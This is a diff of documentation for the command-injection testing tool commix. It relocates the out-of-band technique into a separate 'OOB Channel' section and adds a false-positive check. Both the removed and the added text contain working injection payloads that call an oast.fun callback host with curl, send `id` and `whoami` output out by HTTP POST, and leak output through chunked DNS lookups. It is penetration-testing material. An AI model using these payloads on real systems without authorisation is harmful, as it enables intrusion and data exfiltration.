@@ -20,19 +20,19 @@
     - [Example Payload](#example-payload)
     - [On Unix-like and on Windows targets](#on-unix-like-and-on-windows-targets-2)
     - [Against an evaluation sink (`--eval`)](#against-an-evaluation-sink---eval)
-  - [3. Out-of-Band Technique (Blind)](#3-out-of-band-technique-blind)
-    - [Example Payload](#example-payload-1)
-    - [Reaching the server](#reaching-the-server)
-    - [Recovering output](#recovering-output)
-  - [4. File-Based Technique (Blind)](#4-file-based-technique-blind)
+  - [3. File-Based Technique (Blind)](#3-file-based-technique-blind)
     - [On Unix-like and on Windows targets](#on-unix-like-and-on-windows-targets-3)
     - [Against an evaluation sink (`--eval`)](#against-an-evaluation-sink---eval-1)
     - [File-Based via a temporary directory](#file-based-via-a-temporary-directory)
     - [Checking for a boolean oracle first](#checking-for-a-boolean-oracle-first)
-    - [Example Payload](#example-payload-2)
+    - [Example Payload](#example-payload-1)
     - [Example Scenario](#example-scenario)
     - [Against an evaluation sink (`--eval`)](#against-an-evaluation-sink---eval-2)
     - [On Windows targets](#on-windows-targets)
+- [Out-of-Band (OOB) Channel](#out-of-band-oob-channel)
+  - [Example Payload](#example-payload-2)
+  - [Reaching the server](#reaching-the-server)
+  - [Recovering output](#recovering-output)
 - [Recovering output from time-related techniques](#recovering-output-from-time-related-techniques)
 - [Windows and Unix-like targets at a glance](#windows-and-unix-like-targets-at-a-glance)
 
@@ -48,7 +48,6 @@
 | Boolean-based  | Blind command injection   | Indirect (via the page)   | Fast     | Page differs with the command's result        |
 | Boolean-based  | Blind code injection      | Indirect (via the page)   | Fast     | As above; asked for with `--eval`             |
 | Time-based     | Blind command injection   | Indirect (via timing)     | Slow     | Delay observable in response time             |
-| Out-of-band    | Blind command injection   | Indirect (via own server) | Fast     | Target able to reach out, over HTTP(S) or DNS |
 | File-based     | Blind command injection   | Indirect (via file)       | Moderate | Writable directory and file access            |
 
 The **technique** says how a result comes back and is chosen with `--technique`; the **type** is what
@@ -58,6 +57,10 @@ the finding is reported as, and a whole class of technique can be asked for by i
 Where the output file is written - the web server's document root or a temporary directory such as
 `/tmp` - is a mechanism of the file-based technique, not a technique of its own. Both are reported
 as `File-based` and both are selected with `--technique=f`.
+
+Out-of-band is not in the table above - it is not one of the techniques `--technique` chooses
+between, and runs whenever `--oob` is given rather than being selected by a letter of its own. See
+[Out-of-Band (OOB) Channel](#out-of-band-oob-channel) below.
 
 ### Two separate choices: what is injected into, and how execution is proven
 
@@ -71,8 +74,9 @@ compose, so a technique letter can be given either sink:
 | Shell (default)                | Classic command injection | Blind command injection | Blind command injection | Blind command injection |
 | Evaluated code (with `--eval`) | Classic code injection    | Blind code injection    | Blind code injection    | Blind code injection    |
 
-The out-of-band technique carries whichever sink it is given. Anything else `--technique` names is
-tested against the shell only, and commix says so rather than testing nothing.
+Anything `--technique` names here is tested against the shell only, and commix says so rather than
+testing nothing. The out-of-band channel is separate from this choice entirely - carrying whichever
+sink it is given, on its own `--oob` switch rather than a `--technique` letter.
 
 Every technique works against both Unix-like and Windows targets. What changes is the payload:
 cmd.exe chains commands on `&`, `&&`, `|` and `||` only, expands no arithmetic inside an argument,
@@ -245,6 +249,12 @@ is discarded or never rendered.
 
 In **blind command injection** scenarios, the target server executes the injected commands, but **does not include the output** of those commands in the HTTP response. As a result, attackers receive no direct feedback or visible confirmation of successful execution. Instead, they must rely on **indirect inference techniques**, such as analyzing differences in response times, application behavior, or side effects caused by the injected commands. This lack of explicit output makes blind injections more challenging to exploit, often requiring creative and time-consuming methods to confirm and extract information from the target system.
 
+#### One last check, once every blind technique has had its turn
+
+A results-based or dynamic-code finding is confirmed by an echoed value - the target's own response carries back exactly what was asked for, and nothing further is needed. A blind finding is not: boolean-based, time-based, file-based, tempfile-based and out-of-band each prove themselves only by a yes/no read off a page, a clock, a file or a callback, and any of those can occasionally answer yes to a question that was never really being asked - a slow backend read as a deliberate delay, or a page that happens to vary with what was sent rather than with whether it ran.
+
+Once detection has gone through every applicable technique for a parameter, and every technique that came back positive for it is one of the blind ones above, commix asks the injection point as a whole the same kind of question its own detection already asks of each payload: a short run of known true and false relationships that a real injection answers consistently and a coincidence does not - said once, as `Checking if the injection point on <parameter> is a false positive`, rather than once per technique. Failing this one last check drops the parameter back to *not injectable*, even where an earlier technique appeared to confirm it; passing it is what the `[y/N]` prompt to keep testing other parameters is answering for.
+
 ### Commix supports the following blind injection techniques:
 
 #### 1. Boolean-Based Technique (Blind)
@@ -388,136 +398,7 @@ test{${sleep(5*(76<=ord(substr(rtrim(`uname`),0,1))))}}
 
 Although slower due to its indirect nature, this technique is effective in **highly restrictive environments** where output channels are blocked or sanitized.
 
-#### 3. Out-of-Band Technique (Blind)
-
-This method proves execution through a **channel other than the HTTP response**. The payload makes the
-target contact a server commix is listening on, and the interaction that arrives is the proof.
-
-Nothing has to be reflected in the response and no delay has to be measured, so it reaches injection
-points that leave no trace at all - and unlike timing, it cannot be fooled by network jitter or a slow
-backend. Either the interaction arrived or it did not.
-
-##### Example Payload
-
-```bash
-127.0.0.1;curl -s https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/QOMDZR$((5422%2B4480))QOMDZR;
-```
-
-Two things are being checked at once here.
-
-The **hostname** carries a random token unique to this probe, so a whole boundary sweep can be sent
-first and resolved by a single poll afterwards, rather than waiting on each payload in turn.
-
-The **path** carries a sum for the target to work out. An interaction on its own only proves that
-something reached the server - a filtering appliance that fetches URLs it finds in a parameter would
-produce the same signal, and re-verifying with a fresh token would not tell the two apart. A shell
-that really ran the command sends back `QOMDZR9902QOMDZR`; anything replaying the URL verbatim sends
-the expression instead. The marker around the result keeps it from being confused with a number
-occurring elsewhere in the request.
-
-The sum is written the way the target's shell can work it out. A Unix-like one expands it inside the
-argument, as above; cmd.exe expands no arithmetic there, so the sum is worked out first and the URL
-is built around the result:
-
-```bash
-127.0.0.1&for /f "tokens=* eol=" %i in ('cmd /c "set /a 9851+5220"') do curl -s https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/QOMDZR%iQOMDZR&rem 
-```
-
-PowerShell keeps the URL in single quotes, which cmd.exe passes through untouched, and concatenates
-the sum outside them - nothing is expanded inside a single-quoted PowerShell string.
-
-##### Reaching the server
-
-Not every target has the same client, so commix tries them in turn. Both kinds of channel are tried
-on the boundary that works, and the one that carries output back whole is preferred:
-
-| Client | Unix-like | Windows | Detects | Sends output back |
-|---|---|---|---|---|
-| `curl` | yes | yes, in System32 since Windows 10 1803 | yes | yes, byte for byte from stdin |
-| `wget` | yes | no | yes | yes, though trailing newlines are lost and the size is bound by `ARG_MAX` |
-| `python` | yes, tried first with `--interpreter=python` | no | yes | yes |
-| name lookup | yes | yes | yes | yes, hex-encoded across DNS labels |
-| `powershell` | no | yes | yes | yes |
-
-`certutil` is deliberately absent: it blocks for over a minute per request, and a sweep of those
-would tie up the target's worker pool.
-
-The name lookup is what a target with no HTTP client at all still answers with, and it is often the
-only thing an egress filter lets past. On Unix-like systems `nslookup` is part of an optional package,
-so the payload asks `getent hosts`, `host` and `ping -c1` after it, chained on the separator being
-tested rather than on one of their own, and whichever of them exists does the lookup; on Windows
-`nslookup` is always there.
-
-A DNS query carries no path, so the sum a payload asks the target to work out cannot travel with it.
-A point confirmed that way therefore rests on the interaction alone - and commix names the channel a
-finding came back over, e.g. `out-of-band (over DNS) blind technique`.
-
-Where the shell chains nothing - `;` on Windows, which cmd.exe reads as an argument separator - an
-HTTP client of ours never runs, so only the name lookup is sent there. It can still betray the point
-through the target's *own* command taking the payload as another argument, and commix keeps such a
-finding while going on to look for a boundary that can actually be run through.
-
-`--oob-transport` pins the client, and `--oob-scheme` the scheme its URL uses; see the [[Usage]] page.
-
-##### Recovering output
-
-Where the target has an HTTP client, command output returns over the same channel, in **one
-request**, byte for byte:
-
-```bash
-127.0.0.1;(id)|curl -s --data-binary @- https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/;
-```
-
-Where only name resolution leaves the host, the output travels **in the query names themselves**. It
-is hex-encoded (a DNS label holds letters, digits and hyphens only), cut into 60-character chunks,
-and each chunk is asked for as `<index>.<chunk>.<payload host>`, so the pieces can be put back in
-order. A resolver is free to change the case of what it forwards, which hex survives.
-
-Like every other payload, this one uses **only the separator under test**. Where that separator ends
-a statement, the chunks go out from a loop, which knows how many there are and says so in every
-label:
-
-```bash
-127.0.0.1;VAR=$( (id)|od -An -v -tx1|tr -d ' \n');t=$(( (${#VAR} + 59) / 60 ));i=1;n=1;r(){ nslookup $1;getent hosts $1;host $1;ping -c1 $1;};while [ $i -le ${#VAR} ];do r $n-$t.$(echo $VAR|cut -c$i-$((i+59))).7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun;i=$((i+60));n=$((n+1));done;
-```
-
-Where it does not - `&`, `&&`, `|`, `||` - there is no second statement to write, so the whole thing
-is one pipeline instead: `fold` cuts the chunks, `cat -n` numbers them, and the tab it numbers with
-becomes the label separator:
-
-```bash
-127.0.0.1&(id)|od -An -v -tx1|tr -d ' \n'|fold -w60|cat -n|tr -d ' '|tr '\t' '.'|xargs -I{} env H=7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun sh -c 'nslookup $0.$H&getent hosts $0.$H&host $0.$H&ping -c1 $0.$H' {}&
-```
-
-Only the first of the two can count its own chunks, so only its labels carry a total, as
-`<index>-<total>`. Where a total arrives, the retrieval stops the moment that many chunks are in;
-where none does, it stops once a poll brings nothing new. Either way a break in the numbering is
-what says a chunk never arrived, and the output is reported as incomplete rather than returned as
-though it were whole.
-
-The name travels through the environment and the chunk as an argument because a BSD `xargs` refuses
-to build a replaced argument longer than 255 bytes, which the lookup chain alone exceeds. This form
-carries no total, so the reading end waits out its window and reassembles what arrived.
-
-On a Windows one, where PowerShell does the encoding and the loop:
-
-```bash
-127.0.0.1&powershell.exe -InputFormat none -Command $h=[BitConverter]::ToString([Text.Encoding]::UTF8.GetBytes(([string](cmd /c whoami)).Trim())).Replace('-','');$t=[int][Math]::Ceiling($h.Length/60);$i=0;while($i -lt $h.Length){$c=$h.Substring($i,[Math]::Min(60,$h.Length-$i));nslookup ([string]([int]($i/60)+1)+'-'+[string]$t+'.'+$c+'.7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun');$i+=60}&rem 
-```
-
-Either way this is the practical difference from the time-based technique, which spends several
-requests per character and cannot preserve the original formatting - a short command's output comes
-back in one or two requests, and `--os-shell` is usable over DNS alone.
-
-The same channel confirms command injection, code injection, and the Shellshock module,
-including blind variants where the results-based detection has nothing to match on. It also backs the
-heuristic test: the results-based one reads its answer out of the response and is therefore blind to
-exactly the points this technique exists for.
-
-The technique is **opt-in**, since by default it involves a public third-party server. See `--oob` and
-`--oob-server` in the [[Usage]] page.
-
-#### 4. File-Based Technique (Blind)
+#### 3. File-Based Technique (Blind)
 
 The command output is **not directly returned** in the HTTP response, so it is retrieved through a
 file the target writes instead of through the response itself. This approach involves **redirecting the output of injected commands to a file on the server’s filesystem**. The attacker then attempts to access this file through the web server or other available means. This technique is effective when the application suppresses direct output but allows writing files to a location served by the web server.
@@ -706,6 +587,134 @@ Multi-line output is joined into one line first, so a single number describes it
 many lines it came in, and the length and the characters counted off it always agree. The split is
 written as `[char]32` rather than `" "`, so no quote of its own has to survive cmd.exe's quote
 handling.
+
+---
+
+### Out-of-Band (OOB) Channel
+
+This is not one of the four techniques above, and `--technique` does not select it - `o` is not
+even in the set of letters that option accepts. Whether it runs is `--oob` alone to say, and it
+runs *alongside* whichever technique letters were given, not in place of them: `--oob --technique=r`
+still tries both results-based and out-of-band.
+
+This method proves execution through a **channel other than the HTTP response**. The payload makes
+the target contact a server commix is listening on, and the interaction that arrives is the proof.
+
+Nothing has to be reflected in the response and no delay has to be measured, so it reaches injection
+points that leave no trace at all - and unlike timing, it cannot be fooled by network jitter or a slow
+backend. Either the interaction arrived or it did not.
+
+#### Example Payload
+
+```bash
+127.0.0.1;curl -s https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/QOMDZR$((5422%2B4480))QOMDZR;
+```
+
+Two things are being checked at once here.
+
+The **hostname** carries a random token unique to this probe, so a whole boundary sweep can be sent
+first and resolved by a single poll afterwards, rather than waiting on each payload in turn.
+
+The **path** carries a sum for the target to work out. An interaction on its own only proves that
+something reached the server - a filtering appliance that fetches URLs it finds in a parameter would
+produce the same signal, and re-verifying with a fresh token would not tell the two apart. A shell
+that really ran the command sends back `QOMDZR9902QOMDZR`; anything replaying the URL verbatim sends
+the expression instead. The marker around the result keeps it from being confused with a number
+occurring elsewhere in the request.
+
+The sum is written the way the target's shell can work it out. A Unix-like one expands it inside the
+argument, as above; cmd.exe expands no arithmetic there, so the sum is worked out first and the URL
+is built around the result:
+
+```bash
+127.0.0.1&for /f "tokens=* eol=" %i in ('cmd /c "set /a 9851+5220"') do curl -s https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/QOMDZR%iQOMDZR&rem 
+```
+
+PowerShell keeps the URL in single quotes, which cmd.exe passes through untouched, and concatenates
+the sum outside them - nothing is expanded inside a single-quoted PowerShell string.
+
+#### Reaching the server
+
+Not every target has the same client, so commix tries them in turn. Both kinds of channel are tried
+on the boundary that works, and the one that carries output back whole is preferred:
+
+| Client | Unix-like | Windows | Detects | Sends output back |
+|---|---|---|---|---|
+| `curl` | yes | yes, in System32 since Windows 10 1803 | yes | yes, byte for byte from stdin |
+| `wget` | yes | no | yes | yes, though trailing newlines are lost and the size is bound by `ARG_MAX` |
+| `python` | yes, tried first with `--interpreter=python` | no | yes | yes |
+| name lookup (DNS) | yes | yes | yes | yes, hex-encoded across DNS labels |
+| `powershell` | no | yes | yes | yes |
+
+`certutil` is deliberately absent: it blocks for over a minute per request, and a sweep of those
+would tie up the target's worker pool.
+
+The name lookup is what a target with no HTTP client at all still answers with, and it is often the
+only thing an egress filter lets past. On Unix-like systems `nslookup` is part of an optional package,
+so the payload asks `getent hosts`, `host` and `ping -c1` after it, chained on the separator being
+tested rather than on one of their own, and whichever of them exists does the lookup; on Windows
+`nslookup` is always there.
+
+A DNS query carries no path, so the sum a payload asks the target to work out cannot travel with it.
+A point confirmed that way therefore rests on the interaction alone - and commix names the channel a
+finding came back over, e.g. `out-of-band (over DNS) blind technique`.
+
+Where the shell chains nothing - `;` on Windows, which cmd.exe reads as an argument separator - an
+HTTP client of ours never runs, so only the name lookup is sent there. It can still betray the point
+through the target's *own* command taking the payload as another argument, and commix keeps such a
+finding while going on to look for a boundary that can actually be run through.
+
+`--oob-transport` pins the client, and `--oob-scheme` the scheme its URL uses; see the [[Usage]] page.
+
+#### Recovering output
+
+Where the target has an HTTP client, command output returns over the same channel, in **one
+request**, byte for byte:
+
+```bash
+127.0.0.1;(id)|curl -s --data-binary @- https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/;
+```
+
+Where only name resolution leaves the host, the output travels **in the query names themselves**. It
+is hex-encoded (a DNS label holds letters, digits and hyphens only), cut into 60-character chunks,
+and each chunk is asked for as `<index>.<chunk>.<payload host>`, so the pieces can be put back in
+order. A resolver is free to change the case of what it forwards, which hex survives.
+
+Like every other payload, this one uses **only the separator under test**. Where that separator ends
+a statement, the chunks go out from a loop, which knows how many there are and says so in every
+label:
+
+```bash
+127.0.0.1;VAR=$( (id)|od -An -v -tx1|tr -d ' \n');t=$(( (${#VAR} + 59) / 60 ));i=1;n=1;r(){ nslookup $1;getent hosts $1;host $1;ping -c1 $1;};while [ $i -le ${#VAR} ];do r $n-$t.$(echo $VAR|cut -c$i-$((i+59))).7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun;i=$((i+60));n=$((n+1));done;
+```
+
+Where it does not - `&`, `&&`, `|`, `||` - there is no second statement to write, so the whole thing
+is one pipeline instead: `fold` cuts the chunks, `cat -n` numbers them, and the tab it numbers with
+becomes the label separator:
+
+```bash
+127.0.0.1&(id)|od -An -v -tx1|tr -d ' \n'|fold -w60|cat -n|tr -d ' '|tr '\t' '.'|xargs -I{} env H=7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun sh -c 'nslookup $0.$H&getent hosts $0.$H&host $0.$H&ping -c1 $0.$H' {}&
+```
+
+Only the first of the two can count its own chunks, so only its labels carry a total, as
+`<index>-<total>`. Where a total arrives, the retrieval stops the moment that many chunks are in;
+where none does, it stops once a poll brings nothing new. Either way a break in the numbering is
+what says a chunk never arrived, and the output is reported as incomplete rather than returned as
+though it were whole.
+
+The name travels through the environment and the chunk as an argument because a BSD `xargs` refuses
+to build a replaced argument longer than 255 bytes, which the lookup chain alone exceeds. This form
+carries no total, so the reading end waits out its window and reassembles what arrived.
+
+On a Windows one, where PowerShell does the encoding and the loop:
+
+```bash
+127.0.0.1&powershell.exe -InputFormat none -Command $h=[BitConverter]::ToString([Text.Encoding]::UTF8.GetBytes(([string](cmd /c whoami)).Trim())).Replace('-','');$t=[int][Math]::Ceiling($h.Length/60);$i=0;while($i -lt $h.Length){$c=$h.Substring($i,[Math]::Min(60,$h.Length-$i));nslookup ([string]([int]($i/60)+1)+'-'+[string]$t+'.'+$c+'.7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun');$i+=60}&rem 
+```
+
+Either way this is the practical difference from the time-based technique, which spends several
+requests per character and cannot preserve the original formatting - a short command's output comes
+back in one or two requests, and `--os-shell` is usable over DNS alone.
 
 ---
 
